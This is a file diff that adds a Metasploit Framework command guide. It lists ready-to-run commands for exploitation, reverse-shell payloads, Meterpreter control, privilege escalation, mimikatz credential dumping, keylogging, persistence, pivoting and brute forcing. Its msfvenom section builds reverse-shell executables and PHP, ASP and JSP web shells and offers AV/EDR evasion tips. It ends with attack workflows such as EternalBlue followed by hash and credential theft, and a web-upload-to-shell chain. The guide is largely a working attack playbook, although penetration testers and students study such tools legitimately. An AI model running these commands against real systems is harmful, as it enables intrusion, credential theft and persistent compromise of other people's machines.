@@ -1,0 +1,748 @@
+========================================
+       METASPLOIT FRAMEWORK
+         COMMANDS & GUIDE
+========================================
+
+-----------------------------------------
+STARTING METASPLOIT
+-----------------------------------------
+Launch the Metasploit Framework interactive console:
+    msfconsole
+
+Start with quiet mode (no banner):
+    msfconsole -q
+
+Initialize/update the database:
+    msfdb init
+    msfdb start
+
+Check database connection:
+    db_status
+
+========================================
+        BASIC NAVIGATION
+========================================
+
+-----------------------------------------
+1. SEARCHING FOR MODULES
+-----------------------------------------
+COMMAND:
+    search <keyword>
+
+SEARCH FILTERS:
+    search type:exploit name:smb
+    search platform:windows type:exploit
+    search cve:2017-0144
+    search author:hdm type:auxiliary
+    search rank:excellent
+    
+SEARCH TYPES:
+    type:exploit     - Exploitation modules
+    type:auxiliary   - Scanning, fuzzing, enumeration
+    type:post        - Post-exploitation modules
+    type:payload     - Payloads (shells, meterpreter)
+    type:encoder     - Payload encoders
+    type:nop         - NOP generators
+    type:evasion     - AV evasion modules
+
+EXAMPLES:
+    search ms17-010                    # Search for EternalBlue
+    search type:exploit platform:linux # Linux exploits
+    search smb                         # All SMB-related modules
+    search cve:2021                    # All 2021 CVE exploits
+
+-----------------------------------------
+2. SELECTING MODULES
+-----------------------------------------
+COMMAND:
+    use <module_path>
+
+EXAMPLES:
+    use exploit/windows/smb/ms17_010_eternalblue
+    use auxiliary/scanner/smb/smb_version
+    use post/windows/gather/hashdump
+
+NAVIGATE BACK:
+    back                               # Deselect current module
+
+-----------------------------------------
+3. MODULE INFORMATION
+-----------------------------------------
+COMMAND:
+    info
+
+DISPLAYS:
+    - Module description and author
+    - Available options and defaults
+    - Target platforms
+    - References (CVE, OSVDB, etc.)
+    - Required vs optional settings
+
+ADDITIONAL INFO COMMANDS:
+    info <module_path>                 # Info without selecting
+    show options                       # Current module options
+    show advanced                      # Advanced options
+    show targets                       # Available targets
+    show payloads                      # Compatible payloads
+    show evasion                       # Evasion options
+
+========================================
+       MODULE CONFIGURATION
+========================================
+
+-----------------------------------------
+4. SETTING OPTIONS
+-----------------------------------------
+SET LOCALLY (current module only):
+    set <OPTION> <value>
+
+SET GLOBALLY (all modules):
+    setg <OPTION> <value>
+
+CLEAR OPTIONS:
+    unset <OPTION>
+    unsetg <OPTION>                    # Clear global option
+
+COMMON OPTIONS:
+    set RHOSTS 192.168.1.100           # Target IP(s)
+    set RHOST 192.168.1.100            # Single target
+    set RPORT 445                      # Target port
+    set LHOST 192.168.1.50             # Your IP (for reverse shells)
+    set LPORT 4444                     # Your listening port
+    set TARGETURI /admin               # Web path
+    set SMBUser administrator          # Username
+    set SMBPass password123            # Password
+
+MULTIPLE TARGETS:
+    set RHOSTS 192.168.1.1-254         # IP range
+    set RHOSTS 192.168.1.0/24          # CIDR notation
+    set RHOSTS file:/path/to/ips.txt   # From file
+
+-----------------------------------------
+5. PAYLOAD SELECTION
+-----------------------------------------
+LIST COMPATIBLE PAYLOADS:
+    show payloads
+
+SET PAYLOAD:
+    set payload <payload_path>
+
+COMMON PAYLOADS:
+
+    # Windows Meterpreter (most feature-rich):
+    set payload windows/x64/meterpreter/reverse_tcp
+    set payload windows/meterpreter/reverse_tcp
+    
+    # Windows Shell:
+    set payload windows/x64/shell_reverse_tcp
+    set payload windows/shell/reverse_tcp
+    
+    # Linux Meterpreter:
+    set payload linux/x64/meterpreter/reverse_tcp
+    set payload linux/x86/meterpreter/reverse_tcp
+    
+    # Linux Shell:
+    set payload linux/x64/shell_reverse_tcp
+    
+    # Web Payloads (PHP, Java, etc.):
+    set payload php/meterpreter/reverse_tcp
+    set payload java/meterpreter/reverse_tcp
+    
+    # Staged vs Stageless:
+    # Staged (/) = smaller, needs handler
+    windows/meterpreter/reverse_tcp
+    # Stageless (_) = larger, self-contained
+    windows/meterpreter_reverse_tcp
+
+PAYLOAD OPTIONS:
+    show options                       # After setting payload
+    set LHOST <your_ip>
+    set LPORT <your_port>
+
+========================================
+        EXECUTION
+========================================
+
+-----------------------------------------
+6. RUNNING EXPLOITS
+-----------------------------------------
+EXECUTE:
+    run
+    # or
+    exploit
+
+RUN VARIATIONS:
+    run -j                             # Run as background job
+    run -z                             # Don't interact with session
+    exploit -j -z                      # Background job, no interaction
+
+CHECK VULNERABILITY (without exploiting):
+    check
+
+-----------------------------------------
+7. JOB MANAGEMENT
+-----------------------------------------
+LIST JOBS:
+    jobs
+
+KILL JOB:
+    jobs -k <job_id>
+    jobs -K                            # Kill all jobs
+
+========================================
+       SESSION MANAGEMENT
+========================================
+
+-----------------------------------------
+8. LISTING SESSIONS
+-----------------------------------------
+COMMAND:
+    sessions
+    sessions -l                        # Detailed list
+
+OUTPUT INCLUDES:
+    - Session ID
+    - Type (meterpreter, shell, vnc)
+    - Connection info
+    - Target platform
+
+-----------------------------------------
+9. INTERACTING WITH SESSIONS
+-----------------------------------------
+CONNECT TO SESSION:
+    sessions -i <session_id>
+
+EXAMPLES:
+    sessions -i 1                      # Connect to session 1
+    sessions -i 2                      # Connect to session 2
+
+BACKGROUND CURRENT SESSION:
+    background
+    # or press: Ctrl+Z
+
+-----------------------------------------
+10. SESSION OPERATIONS
+-----------------------------------------
+UPGRADE SHELL TO METERPRETER:
+    sessions -u <session_id>
+
+KILL SESSION:
+    sessions -k <session_id>
+    sessions -K                        # Kill all sessions
+
+RUN COMMAND ON ALL SESSIONS:
+    sessions -c "command" 
+
+RUN SCRIPT ON SESSION:
+    sessions -s <script> -i <id>
+
+========================================
+       METERPRETER COMMANDS
+========================================
+
+-----------------------------------------
+11. SYSTEM INFORMATION
+-----------------------------------------
+COMMANDS:
+    sysinfo                            # System info (OS, arch, hostname)
+    getuid                             # Current user
+    getpid                             # Current process ID
+    ps                                 # List running processes
+    getprivs                           # Available privileges
+
+-----------------------------------------
+12. FILE SYSTEM
+-----------------------------------------
+NAVIGATION:
+    pwd                                # Print working directory
+    cd <directory>                     # Change directory
+    ls                                 # List files
+    dir                                # List files (Windows alias)
+
+FILE OPERATIONS:
+    cat <file>                         # Read file contents
+    download <remote> <local>          # Download file
+    upload <local> <remote>            # Upload file
+    edit <file>                        # Edit file in vim
+    rm <file>                          # Delete file
+    mkdir <directory>                  # Create directory
+    rmdir <directory>                  # Remove directory
+
+SEARCH FILES:
+    search -f *.txt                    # Find .txt files
+    search -f password*                # Find files starting with "password"
+    search -d c:\\users -f *.docx      # Search specific directory
+
+-----------------------------------------
+13. NETWORKING
+-----------------------------------------
+COMMANDS:
+    ipconfig                           # Network interfaces (Windows)
+    ifconfig                           # Network interfaces (Linux)
+    route                              # Routing table
+    arp                                # ARP cache
+    netstat                            # Network connections
+    portfwd                            # Port forwarding
+
+PORT FORWARDING:
+    portfwd add -l 8080 -p 80 -r 10.10.10.100
+    # Forward local 8080 to remote 10.10.10.100:80
+    
+    portfwd list                       # List forwards
+    portfwd delete -l 8080             # Remove forward
+
+-----------------------------------------
+14. PROCESS MANAGEMENT
+-----------------------------------------
+LIST PROCESSES:
+    ps
+
+MIGRATE TO PROCESS:
+    migrate <PID>
+    migrate -N explorer.exe            # Migrate by name
+
+WHY MIGRATE:
+    - Avoid detection (migrate to stable process)
+    - Gain privileges (migrate to SYSTEM process)
+    - Access resources (migrate to lsass for creds)
+
+EXECUTE COMMANDS:
+    execute -f cmd.exe -i -H           # Interactive hidden cmd
+    execute -f notepad.exe             # Run program
+    shell                              # Drop to system shell
+
+-----------------------------------------
+15. PRIVILEGE ESCALATION
+-----------------------------------------
+CHECK CURRENT LEVEL:
+    getuid
+    getprivs
+
+ATTEMPT PRIVILEGE ESCALATION:
+    getsystem
+    
+GETSYSTEM TECHNIQUES:
+    getsystem -t 0                     # Try all techniques (default)
+    getsystem -t 1                     # Named Pipe Impersonation (In Memory/Admin)
+    getsystem -t 2                     # Named Pipe Impersonation (Dropper/Admin)
+    getsystem -t 3                     # Token Duplication (In Memory/Admin)
+    getsystem -t 4                     # Named Pipe Impersonation (RPCSS variant)
+    getsystem -t 5                     # Named Pipe Impersonation (PrintSpooler variant)
+    getsystem -t 6                     # Named Pipe Impersonation (EFSRPC variant - EfsPotato)
+
+IF GETSYSTEM FAILS:
+    # Use local exploit suggester
+    run post/multi/recon/local_exploit_suggester
+    
+    # Then use suggested exploit:
+    background
+    use exploit/windows/local/ms16_075_reflection_juicy
+    set SESSION 1
+    set LHOST <your_ip>
+    run
+
+-----------------------------------------
+16. CREDENTIAL HARVESTING
+-----------------------------------------
+DUMP HASHES:
+    hashdump                           # SAM hashes (Windows)
+    run post/windows/gather/hashdump   # Alternative
+
+DUMP CREDENTIALS (mimikatz):
+    load kiwi                          # Load mimikatz extension
+    creds_all                          # All credentials
+    creds_msv                          # NTLM hashes
+    creds_wdigest                      # Plaintext (if available)
+    creds_kerberos                     # Kerberos tickets
+    lsa_dump_sam                       # SAM database
+    lsa_dump_secrets                   # LSA secrets
+
+ALTERNATIVE MIMIKATZ:
+    run post/windows/gather/credentials/credential_collector
+
+KEYLOGGING:
+    keyscan_start                      # Start keylogger
+    keyscan_dump                       # Dump captured keys
+    keyscan_stop                       # Stop keylogger
+
+-----------------------------------------
+17. PERSISTENCE
+-----------------------------------------
+CREATE PERSISTENCE (Post Module - preferred modern method):
+    use exploit/windows/local/persistence
+    set SESSION 1
+    set PAYLOAD windows/meterpreter/reverse_tcp
+    set LHOST <your_ip>
+    set LPORT 4444
+    set STARTUP USER                   # USER, SYSTEM, or SERVICE
+    run
+
+    NOTE: The old Meterpreter script "run persistence -U -i 5 -p 4444 -r <ip>"
+          was deprecated and removed in Metasploit 5+. Use post/exploit modules.
+
+EXECUTABLE PERSISTENCE (Registry/Startup Folder):
+    use post/windows/manage/persistence_exe
+    set SESSION 1
+    set REXEPATH /path/to/payload.exe
+    set STARTUP USER                   # USER, SYSTEM, or SERVICE
+    run
+
+SERVICE PERSISTENCE:
+    use exploit/windows/local/persistence_service
+    set SESSION 1
+    set PAYLOAD windows/meterpreter/reverse_tcp
+    set LHOST <your_ip>
+    set LPORT 4444
+    run
+
+-----------------------------------------
+18. PIVOTING
+-----------------------------------------
+ADD ROUTE THROUGH SESSION (preferred post module):
+    run post/multi/manage/autoroute SUBNET=10.10.10.0 NETMASK=/24
+
+    # Legacy command (still works but deprecated):
+    run autoroute -s 10.10.10.0/24
+
+    # Or from msfconsole:
+    route add 10.10.10.0/24 <session_id>
+
+LIST ROUTES:
+    route print
+
+SOCKS PROXY:
+    use auxiliary/server/socks_proxy
+    set SRVPORT 1080
+    run -j
+    
+    # Configure proxychains:
+    # Add to /etc/proxychains.conf: socks5 127.0.0.1 1080
+    # Then: proxychains nmap -sT 10.10.10.100
+
+========================================
+       AUXILIARY MODULES
+========================================
+
+-----------------------------------------
+19. SCANNING
+-----------------------------------------
+PORT SCANNING:
+    use auxiliary/scanner/portscan/tcp
+    set RHOSTS 192.168.1.0/24
+    set PORTS 1-1000
+    run
+
+SMB ENUMERATION:
+    use auxiliary/scanner/smb/smb_version
+    set RHOSTS 192.168.1.0/24
+    run
+
+    use auxiliary/scanner/smb/smb_enumshares
+    set RHOSTS 192.168.1.100
+    run
+
+SERVICE DETECTION:
+    use auxiliary/scanner/ssh/ssh_version
+    use auxiliary/scanner/http/http_version
+    use auxiliary/scanner/ftp/ftp_version
+
+VULNERABILITY SCANNING:
+    use auxiliary/scanner/smb/smb_ms17_010    # EternalBlue check
+    set RHOSTS 192.168.1.0/24
+    run
+
+-----------------------------------------
+20. BRUTE FORCING
+-----------------------------------------
+SSH BRUTE FORCE:
+    use auxiliary/scanner/ssh/ssh_login
+    set RHOSTS 192.168.1.100
+    set USER_FILE /usr/share/wordlists/users.txt
+    set PASS_FILE /usr/share/wordlists/rockyou.txt
+    set STOP_ON_SUCCESS true
+    run
+
+SMB BRUTE FORCE:
+    use auxiliary/scanner/smb/smb_login
+    set RHOSTS 192.168.1.100
+    set SMBUser administrator
+    set PASS_FILE /usr/share/wordlists/rockyou.txt
+    run
+
+FTP BRUTE FORCE:
+    use auxiliary/scanner/ftp/ftp_login
+    set RHOSTS 192.168.1.100
+    set USER_FILE users.txt 
+    set PASS_FILE passwords.txt
+    run
+
+========================================
+       POST-EXPLOITATION
+========================================
+
+-----------------------------------------
+21. POST MODULES
+-----------------------------------------
+USE POST MODULE:
+    use post/<module_path>
+    set SESSION <session_id>
+    run
+
+    # Or from meterpreter:
+    run post/windows/gather/enum_logged_on_users
+
+COMMON POST MODULES:
+
+WINDOWS ENUMERATION:
+    run post/windows/gather/enum_logged_on_users
+    run post/windows/gather/enum_shares
+    run post/windows/gather/enum_applications
+    run post/windows/gather/enum_domain
+    run post/windows/gather/checkvm
+
+WINDOWS CREDENTIAL GATHERING:
+    run post/windows/gather/credentials/credential_collector
+    run post/windows/gather/cachedump
+    run post/windows/gather/lsa_secrets
+    run post/windows/gather/smart_hashdump
+
+LINUX ENUMERATION:
+    run post/linux/gather/enum_system
+    run post/linux/gather/enum_users_history
+    run post/linux/gather/checkvm
+    run post/linux/gather/hashdump
+
+LOCAL EXPLOIT SUGGESTER:
+    run post/multi/recon/local_exploit_suggester
+
+========================================
+       DATABASE INTEGRATION
+========================================
+
+-----------------------------------------
+22. DATABASE COMMANDS
+-----------------------------------------
+CHECK STATUS:
+    db_status
+
+IMPORT SCAN RESULTS:
+    db_import /path/to/nmap_scan.xml
+    db_import /path/to/nessus_scan.nessus
+
+VIEW HOSTS:
+    hosts
+    hosts -c address,os_name,purpose
+
+VIEW SERVICES:
+    services
+    services -p 445                    # Filter by port
+    services -s http                   # Filter by service
+
+VIEW VULNERABILITIES:
+    vulns
+
+VIEW CREDENTIALS:
+    creds
+    creds -t NTLM                      # Filter by type
+
+EXPORT DATA:
+    db_export -f xml /path/to/export.xml
+
+========================================
+       PAYLOAD GENERATION
+========================================
+
+-----------------------------------------
+23. MSFVENOM
+-----------------------------------------
+Generate payloads outside of msfconsole.
+
+BASIC SYNTAX:
+    msfvenom -p <payload> LHOST=<ip> LPORT=<port> -f <format> -o <output>
+
+WINDOWS EXECUTABLES:
+    # 64-bit Meterpreter:
+    msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f exe -o shell.exe
+    
+    # 32-bit Meterpreter:
+    msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f exe -o shell.exe
+
+LINUX EXECUTABLES:
+    msfvenom -p linux/x64/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f elf -o shell.elf
+
+WEB PAYLOADS:
+    # PHP:
+    msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f raw -o shell.php
+    
+    # ASP:
+    msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f asp -o shell.asp
+    
+    # JSP:
+    msfvenom -p java/jsp_shell_reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f raw -o shell.jsp
+    
+    # WAR (Tomcat):
+    msfvenom -p java/jsp_shell_reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f war -o shell.war
+
+SCRIPTING PAYLOADS:
+    # Python:
+    msfvenom -p python/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f raw
+    
+    # PowerShell:
+    msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f psh -o shell.ps1
+
+ENCODED PAYLOADS:
+    msfvenom -p windows/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -e x86/shikata_ga_nai -i 5 -f exe -o encoded.exe
+
+    WARNING: Encoders like shikata_ga_nai are NO LONGER effective against
+    modern AV/EDR solutions. They are trivially detected by signature and
+    heuristic analysis. For modern evasion, consider:
+    - Custom payload development
+    - Metasploit evasion modules (use type:evasion to search)
+    - Payload encryption (msfvenom --encrypt)
+    - Shellcode loaders with custom obfuscation
+
+LIST AVAILABLE:
+    msfvenom -l payloads              # List payloads
+    msfvenom -l encoders              # List encoders
+    msfvenom -l formats               # List output formats
+
+========================================
+       HANDLER SETUP
+========================================
+
+-----------------------------------------
+24. MULTI/HANDLER
+-----------------------------------------
+Used to catch reverse connections from payloads.
+
+SETUP:
+    use exploit/multi/handler
+    set payload windows/x64/meterpreter/reverse_tcp
+    set LHOST 0.0.0.0
+    set LPORT 4444
+    run -j                             # Run as background job
+
+WORKFLOW:
+    1. Generate payload with msfvenom
+    2. Set up handler with matching payload
+    3. Deliver payload to target
+    4. Receive connection
+
+========================================
+        COMMON WORKFLOWS
+========================================
+
+-----------------------------------------
+WORKFLOW 1: ETERNALBLUE (MS17-010)
+-----------------------------------------
+    # Check if vulnerable
+    use auxiliary/scanner/smb/smb_ms17_010
+    set RHOSTS 192.168.1.100
+    run
+    
+    # Exploit
+    use exploit/windows/smb/ms17_010_eternalblue
+    set RHOSTS 192.168.1.100
+    set payload windows/x64/meterpreter/reverse_tcp
+    set LHOST 192.168.1.50
+    run
+    
+    # Post-exploitation
+    getuid
+    hashdump
+    load kiwi
+    creds_all
+
+-----------------------------------------
+WORKFLOW 2: WEB APP TO SHELL
+-----------------------------------------
+    # Generate PHP payload
+    msfvenom -p php/meterpreter/reverse_tcp LHOST=192.168.1.50 LPORT=4444 -f raw -o shell.php
+    
+    # Setup handler
+    use exploit/multi/handler
+    set payload php/meterpreter/reverse_tcp
+    set LHOST 192.168.1.50
+    set LPORT 4444
+    run -j
+    
+    # Upload shell.php via web vulnerability
+    # Trigger shell by visiting URL
+    
+    # Interact with session
+    sessions -i 1
+
+-----------------------------------------
+WORKFLOW 3: PIVOTING TO INTERNAL NETWORK
+-----------------------------------------
+    # From existing meterpreter session
+    run post/multi/manage/autoroute SUBNET=10.10.10.0 NETMASK=/24
+    
+    # Scan internal network through pivot
+    use auxiliary/scanner/portscan/tcp
+    set RHOSTS 10.10.10.0/24
+    set PORTS 22,80,443,445,3389
+    run
+    
+    # Exploit internal target
+    use exploit/windows/smb/ms17_010_eternalblue
+    set RHOSTS 10.10.10.50
+    set payload windows/x64/meterpreter/reverse_tcp
+    set LHOST <your_internal_pivot_ip>
+    run
+
+-----------------------------------------
+WORKFLOW 4: CREDENTIAL HARVESTING
+-----------------------------------------
+    # Escalate privileges
+    getsystem
+    
+    # Dump SAM hashes
+    hashdump
+    
+    # Load mimikatz
+    load kiwi
+    creds_all
+    
+    # Get Kerberos tickets
+    creds_kerberos
+    kerberos_ticket_list
+    
+    # Screenshot and keylog
+    screenshot
+    keyscan_start
+    # ... wait ...
+    keyscan_dump
+    keyscan_stop
+
+========================================
+       QUICK REFERENCE
+========================================
+
+ESSENTIAL COMMANDS:
+    msfconsole              - Start Metasploit
+    search <term>           - Find modules
+    use <module>            - Select module
+    info                    - Module details
+    show options            - Required settings
+    set <opt> <val>         - Configure option
+    run / exploit           - Execute module
+    sessions -l             - List sessions
+    sessions -i <id>        - Connect to session
+    background              - Background session
+
+METERPRETER ESSENTIALS:
+    sysinfo                 - System info
+    getuid                  - Current user
+    getsystem               - Escalate privileges
+    hashdump                - Dump password hashes
+    load kiwi               - Load mimikatz
+    shell                   - System shell
+    upload/download         - File transfer
+    portfwd                 - Port forwarding
+    migrate                 - Move to process
+
+RESOURCES:
+    Official Docs: https://docs.metasploit.com/
+    Rapid7 Blog:   https://www.rapid7.com/blog/
+    ExploitDB:     https://www.exploit-db.com/
